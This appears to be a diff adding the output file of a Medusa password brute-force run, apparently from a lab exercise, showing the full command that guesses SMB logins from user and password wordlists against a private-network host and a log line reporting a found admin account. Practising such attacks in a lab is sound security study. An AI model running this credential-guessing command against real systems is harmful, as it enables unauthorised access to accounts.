@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-20 00:13:13)
+# medusa -h 192.168.56.20 -U /media/sf_wordlists/usuarios.txt -P /media/sf_wordlists/senha-smb.txt -M smbnt -t 1 -v 6 -O /home/kali/projeto-medusa/resultados/resultado-smb.txt 
+2026-12-20 00:13:13 ACCOUNT FOUND: [smbnt] Host: 192.168.56.20 User: msfadmin Password: [REDACTED] [SUCCESS (ADMIN$ - Access Allowed)]
+# Medusa has finished (2026-12-20 00:13:13).
